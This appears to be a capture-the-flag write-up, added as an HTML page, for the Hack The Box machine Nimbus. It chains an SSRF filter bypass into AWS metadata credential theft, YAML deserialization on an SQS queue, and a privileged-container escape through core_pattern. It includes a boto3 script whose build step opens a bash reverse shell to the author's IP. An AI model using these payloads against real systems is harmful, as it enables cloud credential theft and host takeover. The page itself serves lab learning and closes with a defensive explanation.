@@ -1,0 +1,285 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Nimbus - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Nimbus, a hard Hack The Box machine: SSRF against an AWS emulator, IAM credential theft from the metadata service, deserialization in an SQS queue, and a container escape via core_pattern.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Nimbus</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-08-31">August 31, 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>17 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty hard">Hard</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">SSRF</span>
+                <span class="writeup-tag">AWS</span>
+                <span class="writeup-tag">SQS</span>
+                <span class="writeup-tag">Deserialization</span>
+                <span class="writeup-tag">Docker</span>
+                <span class="writeup-tag">Container Escape</span>
+                <span class="writeup-tag">Privileged</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/nimbus/nimbus.png" alt="Nimbus" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Nimbus exposes SSH and a web app:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/01.png" alt="nmap with ports 22 and 80." width="1047" height="368" loading="lazy" decoding="async"></figure>
+<p><code>nimbus.htb</code> hosts an internal job scheduler built by Nimbus Labs:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/02.png" alt="Nimbus homepage: internal job scheduler." width="1908" height="307" loading="lazy" decoding="async"></figure>
+<p>Its health API leaks what sits behind it - a queue endpoint pointing at <code>aws.nimbus.htb</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/03.png" alt="/api/v/health with the queue endpoint." width="638" height="380" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/04.png" alt="Homepage detail: how do I submit a job." width="781" height="642" loading="lazy" decoding="async"></figure>
+<p><code>aws.nimbus.htb</code> answers with an AWS error: it is an emulator we can talk to.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/05.png" alt="aws.nimbus.htb: InvalidClientTokenId." width="962" height="320" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/06.png" alt="Looking the error up on Stack Overflow." width="1065" height="695" loading="lazy" decoding="async"></figure>
+<p>We keep digging and find the job submission form: it takes a URL to a <code>.yaml</code> file and blocks internal addresses and metadata endpoints.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/07.png" alt="Submit Job form with its URL restrictions." width="887" height="708" loading="lazy" decoding="async"></figure>
+<p>Login is unavailable (SSO is migrating to Okta), but the submitter is unauthenticated during the migration window:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/08.png" alt="Notice: SSO migrating to Okta; the submitter asks for no auth." width="682" height="337" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/09.png" alt="The same Submit Job form." width="887" height="708" loading="lazy" decoding="async"></figure>
+<p>Something tells me the path goes through this SSRF.</p>
+
+<h2 id="ssrf">From SSRF to the AWS metadata service</h2>
+<p>First, a trick to get past the <code>.yml</code> check: append a <code>#</code>. The URL ends in <code>.yml</code> as far as the validator is concerned, but the real request stops before the fragment:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/10.png" alt="URL http://10.10.14.133/hola#.yml." width="832" height="196" loading="lazy" decoding="async"></figure>
+<p>The request reaches our server:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/11.png" alt="Server log: GET /hola." width="665" height="48" loading="lazy" decoding="async"></figure>
+<p>And the job preview returns the content:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/12.png" alt="Preview: Fetched .../hola#.yml, HTTP 200, "Hola"." width="756" height="350" loading="lazy" decoding="async"></figure>
+<p>Now we need to aim at an internal address without tripping the filter. We try numeric values: the IP as a decimal integer.</p>
+<pre data-language="text"><code>Value = A × 256³ + B × 256² + C × 256¹ + D × 256⁰</code></pre>
+<p>Or just with code:</p>
+<pre data-language="python"><code>def ip_a_decimal(ip):
+    octetos = list(map(int, ip.split('.')))
+    return (octetos[0] &lt;&lt; 24) + (octetos[1] &lt;&lt; 16) + (octetos[2] &lt;&lt; 8) + octetos[3]
+print(ip_a_decimal("10.10.14.133"))</code></pre>
+<p>Sending <code>2130706433</code> (127.0.0.1 in decimal) gets the request through:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/13.png" alt="Preview: http://2130706433/hola#.yml returns 301." width="912" height="533" loading="lazy" decoding="async"></figure>
+<p>We now have an SSRF that can hit internal ports. We try <code>5000</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/14.png" alt="URL http://2130706433:5000/%.yml." width="691" height="238" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/15.png" alt="Port 5000 answers with the same Nimbus page we're on." width="671" height="573" loading="lazy" decoding="async"></figure>
+<p>Then I remembered a classic AWS route: <code>169.254.169.254</code>, the metadata service where temporary credentials live. The interesting path is:</p>
+<pre data-language="text"><code>http://169.254.169.254/latest/meta-data/iam/security-credentials/</code></pre>
+<p>We point there (in decimal, <code>2852039166</code>, with <code>#.yml</code> to pass the filter) and get the IAM role name:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/16.png" alt="HTTP 200 with "nimbus-web-role"." width="776" height="353" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/17.png" alt="The full decimal metadata URL with the role and #.yml." width="663" height="292" loading="lazy" decoding="async"></figure>
+<p>Requesting that role returns its temporary credentials:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/18.png" alt="JSON with AccessKeyId, SecretAccessKey and Token." width="707" height="457" loading="lazy" decoding="async"></figure>
+<p>We export them:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/19.png" alt="export AWS_ACCESS_KEY_ID, AWS_SECRET_ACCESS_KEY, AWS_SESSION_TOKEN..." width="1901" height="321" loading="lazy" decoding="async"></figure>
+<p>And configure the AWS CLI:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/20.png" alt="aws configure with the credentials." width="906" height="311" loading="lazy" decoding="async"></figure>
+<p>To avoid retyping the URL on every command we fix the emulator endpoint, then check who we are:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/21.png" alt="sts get-caller-identity: assumed-role/nimbus-web-role." width="867" height="266" loading="lazy" decoding="async"></figure>
+
+<h2 id="sqs">The SQS queue and deserialization</h2>
+<p>Since we know there is an SQS, we enumerate the queues:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/22.png" alt="sqs list-queues: nimbus-jobs on floci:4566." width="625" height="218" loading="lazy" decoding="async"></figure>
+<p>Let's see what is in it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/23.png" alt="Attributes of the nimbus-jobs queue." width="975" height="347" loading="lazy" decoding="async"></figure>
+<p>We craft a <code>payload.yaml</code> with a PyYAML deserialization trick and send it straight to the queue:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/24.png" alt="payload.yaml with !!python/object/apply:os.system and aws sqs send-message." width="970" height="816" loading="lazy" decoding="async"></figure>
+<p>And yes, this was the way in. How did we figure it out? When we sent a YAML through the web app, the message was clear:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/25.png" alt="The web app parses the YAML and queues it." width="588" height="82" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/26.png" alt="Parsed with safe_load. No execution at submission." width="402" height="37" loading="lazy" decoding="async"></figure>
+<p>The key words are "at submission time": sanitizing happens when the web app pushes the YAML to the queue. But if we talk to AWS directly and the worker consumes the message, does it still apply? Worth trying.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/27.png" alt="Reverse shell as worker." width="836" height="262" loading="lazy" decoding="async"></figure>
+
+<h2 id="container">Inside the worker container</h2>
+<p>We land in a container. First thing is to see what else is around: in <code>/etc/hosts</code> we are <code>.3</code>, not <code>.2</code> - so something else exists on the network.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/28.png" alt="Worker /etc/hosts; aws.nimbus.htb is 172.18.0.1." width="638" height="355" loading="lazy" decoding="async"></figure>
+<p>Scanning ports on <code>172.18.0.2</code> shows <code>4566</code> open:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/29.png" alt="Port scan of the neighbouring container." width="1496" height="62" loading="lazy" decoding="async"></figure>
+<p>And that is exactly the port from the queue URL:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/30.png" alt="The queue URL uses http://floci:4566/..." width="630" height="38" loading="lazy" decoding="async"></figure>
+<p>Pinging <code>floci</code> confirms it is the container we were enumerating:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/31.png" alt="floci resolves to 172.18.0.2 (nimbus-floci.nimbus-net)." width="826" height="116" loading="lazy" decoding="async"></figure>
+<p>Digging in, <em>Floci</em> is a lightweight AWS emulator (LocalStack-style) that runs in Docker containers - which means we can reach its configuration and try to escalate:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/32.png" alt="What Floci is, and what PrivEsc means here." width="702" height="406" loading="lazy" decoding="async"></figure>
+
+<h2 id="privesc">From worker to root (and out of the container)</h2>
+<p>The key idea: the attacker does not turn UID 1000 into UID 0. What happens is that the entrypoint detects root, decides it is not, and the process ends up as root anyway.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/33.png" alt="The entrypoint detects root, decides it isn't, and runs as root." width="746" height="512" loading="lazy" decoding="async"></figure>
+<p>The point is that we control the container config, including <code>privilegedMode</code>. A privileged container has <code>CAP_SYS_ADMIN</code>, which lets us write to <code>/proc/sys/kernel/core_pattern</code> - that is the escape primitive.</p>
+<p>One obstacle: the <code>floci/floci</code> image checks whether it runs as root and drops to <code>nobody</code> if so:</p>
+<pre data-language="bash"><code>if [ "$(id -u)" = "0" ]; then
+     exec su -c "$@" nobody
+fi</code></pre>
+<p>But <code>id</code> is called through bash, and bash lets you export functions as environment variables with <code>BASH_FUNC_%</code>. Define <code>BASH_FUNC_id%%</code> and the check lies, so the entrypoint never drops privileges.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/34.png" alt="Root shell in the container created by CodeBuild." width="851" height="598" loading="lazy" decoding="async"></figure>
+<p>We automate the whole thing with this script, which creates a privileged CodeBuild project against <code>floci:4566</code> and starts the build:</p>
+<pre data-language="python"><code>cat &lt;&lt; 'EOF' &gt; codebuild-exploit.py
+import boto3
+
+buildspec = """version: 0.2
+phases:
+  build:
+    commands:
+      - echo "Shell coming to you!"
+      - bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.14.133/4444 0&gt;&amp;1' || true
+"""
+
+cb = boto3.client(
+    'codebuild',
+    endpoint_url='http://floci:4566',
+    aws_access_key_id='test',
+    aws_secret_access_key='test',
+    region_name='us-east-1'
+)
+
+try:
+    cb.delete_project(name='shell')
+except:
+    pass
+
+cb.create_project(
+    name='shell',
+    source={
+        'type': 'NO_SOURCE'
+    },
+    artifacts={
+        'type': 'NO_ARTIFACTS'
+    },
+    environment={
+        'type': 'LINUX_CONTAINER',
+        'computeType': 'BUILD_GENERAL1_SMALL',
+        'image': 'floci/floci:latest',
+        'privilegedMode': True,
+    },
+    serviceRole='arn:aws:iam::000000000000:role/codebuild-role',
+)
+
+r = cb.start_build(
+    projectName='shell',
+    environmentVariablesOverride=[
+        {
+            'name': 'BASH_FUNC_id%%',
+            'value': '() { echo uid=1000; }',
+            'type': 'PLAINTEXT'
+        }
+    ],
+    buildspecOverride=buildspec,
+)
+
+print("Build:", r['build']['id'])
+EOF</code></pre>
+<p>Now, as root in this new container, comes the interesting part - making the <strong>host</strong> run a script we define. We follow HackTricks to enumerate and exploit:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/35.png" alt="HackTricks: abusing /proc/sys and /sys in privileged containers." width="883" height="668" loading="lazy" decoding="async"></figure>
+<p>First check whether we can write to <code>core_pattern</code>; if so, the exit status is 0:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/36.png" alt="[-w /proc/sys/kernel/core_pattern] and $? = 0: writable." width="616" height="175" loading="lazy" decoding="async"></figure>
+<p>We can escape. Now we need the container's OverlayFS path. There is no <code>mount</code> available...</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/37.png" alt="mount does not exist in the container." width="921" height="136" loading="lazy" decoding="async"></figure>
+<p>...so we read it from <code>/proc/self/mountinfo</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/38.png" alt="OverlayFS upperdir under /var/lib/containerd/..." width="1085" height="181" loading="lazy" decoding="async"></figure>
+<p>We write a script that copies root's flag to a path we can see from the container:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/39.png" alt="root.sh: cat /root/root.txt > $overlay/root.txt" width="1291" height="287" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/40.png" alt="exploit_root.sh pointing at the overlay, then chmod +x." width="1180" height="557" loading="lazy" decoding="async"></figure>
+<p>And a binary that crashes to trigger the core dump:</p>
+<pre data-language="c"><code>int main(void) {
+  char buf[1];
+  for (int i = 0; i &lt; 100; i++) buf[i] = 1;
+  return 0;
+}</code></pre>
+<p>We compile it on our machine, move it to the victim, and when it runs the host kernel launches our script as root:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/nimbus/41.png" alt="Hack The Box confirming Nimbus is solved." width="868" height="497" loading="lazy" decoding="async"></figure>
+
+<h2 id="explanation">Why this escape works: abusing <code>core_pattern</code></h2>
+<h3>What a core dump is</h3>
+<p>When a process crashes on Linux (segfault, stack smashing...), the kernel can write a <strong>core dump</strong>: a snapshot of the process memory. To decide how and where to store it, it reads <code>/proc/sys/kernel/core_pattern</code>.</p>
+<p>If <code>core_pattern</code> starts with <code>|</code>, the kernel reads it as: <em>instead of writing a file, run this program and feed it the core dump on stdin</em>.</p>
+<pre data-language="text"><code>|/usr/share/apport/apport %p %s %c %d %P %E</code></pre>
+<p>That is a legitimate feature - Ubuntu uses it for Apport, its crash reporter.</p>
+<h3>The problem: who runs that program</h3>
+<p><strong>The host kernel</strong>, as <code>uid=0</code>, outside any namespace, cgroup or container. No restrictions.</p>
+<h3>What is actually exploited</h3>
+<p>Three conditions line up with <code>--privileged</code>:</p>
+<ul>
+<li><strong>core_pattern is writable</strong>: normally it is protected, but with <code>--privileged</code> the container mounts procfs and sysfs without the usual protections, so you can write to it directly.</li>
+<li><strong>The overlayfs upperdir is reachable</strong>: the container filesystem is a layer on top of the host's; the <code>upperdir</code> physically exists on the host. Write <code>/shell.sh</code> inside the container and it exists as <code>$overlay/shell.sh</code> on the host.</li>
+<li><strong>The crash happens inside the container</strong>: the kernel is shared. When the process crashes, the host kernel reads <code>core_pattern</code> (already modified) and runs the script.</li>
+</ul>
+<pre data-language="text"><code>Container:    /shell.sh
+Host (disk):  /var/lib/containerd/.../snapshots/200/fs/shell.sh
+              ↑ same file, two views</code></pre>
+<h3>The full flow</h3>
+<pre data-language="text"><code>[Container]                          [Host - Kernel]
+
+1. Write /shell.sh            →      exists at $overlay/shell.sh
+
+2. Write to                   →      /proc/sys/kernel/core_pattern
+   core_pattern:                     = "|$overlay/shell.sh"
+   "|$overlay/shell.sh"
+
+3. ./crash (stack smashing)   →      kernel detects the crash
+                                     reads core_pattern
+                                     runs $overlay/shell.sh
+                                     as root, on the HOST
+                                     outside the container</code></pre>
+<h3>The root of the problem</h3>
+<p>Containers are <strong>not</strong> a strong security boundary on their own: they are namespaces and cgroups - resource isolation, not kernel isolation. The kernel is shared.</p>
+<p><code>--privileged</code> breaks almost all the isolation Docker adds:</p>
+<ul>
+<li>Mounts <code>/proc</code> and <code>/sys</code> without restrictions.</li>
+<li>Grants access to every host device.</li>
+<li>Turns off AppArmor/SELinux restrictions.</li>
+<li>Lets you modify kernel interfaces such as <code>core_pattern</code>.</li>
+</ul>
+<p>That is why <code>--privileged</code> in production is basically root on the host.</p>
+
+        </div>
+  </article>
+</body>
+</html>
